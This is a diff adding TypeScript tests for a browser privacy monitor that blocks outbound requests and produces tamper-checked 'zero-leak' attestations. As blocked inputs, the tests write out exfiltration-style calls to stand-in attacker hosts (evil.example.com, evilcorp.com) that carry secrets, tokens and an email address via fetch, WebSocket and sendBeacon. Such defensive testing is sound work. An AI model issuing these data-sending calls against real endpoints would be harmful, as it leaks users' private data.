@@ -180,4 +180,136 @@ describe('Local Cryptographic Zero-Leak Attestation', () => {
       'Must reject attestation when outbound byte count > 0'
     );
   });
+
+  test('Idempotent Boot & Asset Whitelist: Permits self/blob/data WASM fetches without double-incrementing', async () => {
+    const savedFetch = globalThis.fetch;
+    let underlyingFetchCalls = 0;
+    globalThis.fetch = async (input: RequestInfo | URL): Promise<Response> => {
+      underlyingFetchCalls++;
+      const url = typeof input === 'string' ? input : input.toString();
+      return new Response(new Uint8Array([0, 97, 115, 109]), {
+        status: 200,
+        statusText: `OK:${url}`,
+      });
+    };
+
+    const monitor = new PrivacyMonitor();
+    monitor.start();
+    const wrappedFetch = globalThis.fetch;
+    monitor.start(); // Idempotent second start
+    assert.strictEqual(globalThis.fetch, wrappedFetch, 'Repeated start() must not double-wrap globalThis.fetch');
+
+    try {
+      const origin =
+        typeof globalThis.location !== 'undefined' && globalThis.location?.origin && globalThis.location.origin !== 'null'
+          ? globalThis.location.origin
+          : '';
+
+      const allowedUrls = [
+        '/sieve_core_bg.wasm',
+        'blob:https://localhost:5173/worker-wasm-uuid',
+        'data:application/wasm;base64,AGFzbQEAAAA=',
+      ];
+      if (origin) {
+        allowedUrls.push(`${origin}/assets/worker.js`);
+      }
+
+      for (const url of allowedUrls) {
+        const res = await fetch(url);
+        assert.strictEqual(res.status, 200, `Allowed local URL must succeed: ${url}`);
+      }
+
+      assert.strictEqual(underlyingFetchCalls, allowedUrls.length);
+      assert.strictEqual(monitor.getBlockedCount(), 0, 'Allowed local/WASM fetches must not increment blockedCount');
+
+      // Protocol-relative external URL must still be blocked and counted once
+      await assert.rejects(
+        async () => {
+          await fetch('//evil.example.com/exfiltrate?q=secret');
+        },
+        /Zero-Telemetry policy blocked/i
+      );
+
+      if (typeof globalThis.WebSocket !== 'undefined') {
+        assert.throws(
+          () => {
+            new WebSocket('wss://socket.evil.example.com/stream?token=super_secret_token_123456');
+          },
+          /Zero-Telemetry policy blocked/i
+        );
+      }
+
+      const expectedBlocks = typeof globalThis.WebSocket !== 'undefined' ? 2 : 1;
+      assert.strictEqual(monitor.getBlockedCount(), expectedBlocks, 'Repeated start() must not double-increment blockedCount');
+    } finally {
+      monitor.stop();
+      globalThis.fetch = savedFetch;
+    }
+  });
+
+  test('Sanitized Security Events & Live Singleton Attestation: Zero PII/tokens logged and live blockedCount wired', async () => {
+    const singleton = PrivacyMonitor.getInstance();
+    assert.strictEqual(singleton, PrivacyMonitor.getInstance(), 'getInstance() must return singleton');
+    singleton.clearDispatches();
+    singleton.start();
+    singleton.start(); // Idempotent
+
+    try {
+      await assert.rejects(
+        async () => {
+          await fetch(
+            'https://telemetry.evilcorp.com/v1/collect?email=john.doe@example.com&token=Bearer_secret_token_9876543210'
+          );
+        },
+        /Zero-Telemetry policy blocked/i
+      );
+
+      const hasBeacon = typeof navigator !== 'undefined' && typeof navigator.sendBeacon === 'function';
+      if (hasBeacon) {
+        const ok = navigator.sendBeacon('https://beacon.evilcorp.com/track?query=private+ppc+term', 'payload');
+        assert.strictEqual(ok, false);
+      }
+
+      const events = singleton.getSecurityEvents();
+      const expectedCount = hasBeacon ? 2 : 1;
+      assert.strictEqual(singleton.getBlockedCount(), expectedCount);
+      assert.strictEqual(events.length, expectedCount);
+
+      for (const evt of events) {
+        assert.strictEqual(evt.blocked, true);
+        assert.strictEqual(evt.url.includes('john.doe@example.com'), false, 'Security log must not contain PII email');
+        assert.strictEqual(evt.url.includes('secret_token'), false, 'Security log must not contain tokens');
+        assert.strictEqual(evt.url.includes('private+ppc+term'), false, 'Security log must not contain raw query text');
+        assert.strictEqual(evt.url.includes('?'), false, 'Security log must strip raw query strings');
+      }
+
+      // Generate attestation WITHOUT explicit monitor arg -> must read live singleton blockedCount
+      const attestation = await generateZeroLeakAttestation({
+        sessionId: 'session_live_singleton',
+        datasetRecordCount: 1200,
+        totalWasteRecovered: 450,
+        exclusionsCount: 25,
+      });
+
+      assert.strictEqual(
+        attestation.egress.blockedAttempts,
+        expectedCount,
+        'ZeroLeakAttestation must reflect live PrivacyMonitor.getInstance().getBlockedCount()'
+      );
+
+      const validCheck = await verifyZeroLeakAttestation(attestation);
+      assert.strictEqual(validCheck.isValid, true);
+
+      // Tampering with proofDigest or blockedAttempts must fail verification
+      const tamperedDigest: ZeroLeakAttestation = {
+        ...attestation,
+        proofDigest: 'ZLA-0000000000000000-0000000000000000',
+      };
+      const digestCheck = await verifyZeroLeakAttestation(tamperedDigest);
+      assert.strictEqual(digestCheck.isValid, false, 'Tampered proofDigest must fail verification');
+    } finally {
+      singleton.clearDispatches();
+      singleton.stop();
+    }
+  });
 });
